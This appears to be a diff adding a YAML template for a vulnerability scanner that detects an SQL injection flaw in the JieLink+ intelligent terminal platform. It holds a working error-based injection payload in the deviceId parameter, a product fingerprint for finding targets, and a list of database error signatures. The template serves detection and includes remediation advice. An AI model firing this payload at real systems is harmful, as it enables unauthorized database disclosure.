@@ -1,0 +1,89 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0035
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /mobile/Remote/GetParkController
+    Headers: |-
+      Cookie: DefaultSystem=Mobile; ASP.NET_SessionId=533gfzuselgriachdgogkug5
+      Content-Type: application/x-www-form-urlencoded
+    PostData: deviceId=1'and/**/extractvalue(1,concat(char(126),database()))and'
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - info-leak
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JieLink+智能终端操作平台存在sql注入漏洞
+    Description: |-
+      jieLink+智能终端操作平台deviceId参数存在sql注入漏洞，攻击者利用此漏洞可导致数据库的敏感信息泄露。
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 指纹：title="JieLink+智能终端操作平台"
+  en:
+    Name: JieLink+ Intelligent Terminal Operation Platform SQL Injection Vulnerability
+    Description: |-
+      The deviceId parameter of the jieLink+ intelligent terminal operation platform has a SQL injection vulnerability; attackers can exploit this vulnerability to cause the leakage of sensitive database information.
+      The injected payload makes the database raise an error; the judgment is made when the response body contains a database error signature — the error indicates that the injected content reached the SQL syntax layer and the application does not suppress errors.
+      Does not match when the application shows a unified error page/disables detailed errors (boolean-based or time-based blind injection templates should be used instead); the error signature list can be added to or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable detailed database error output and return a unified error page in production.
+    AffectedProducts: 'Fingerprint: title="JieLink+智能终端操作平台"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
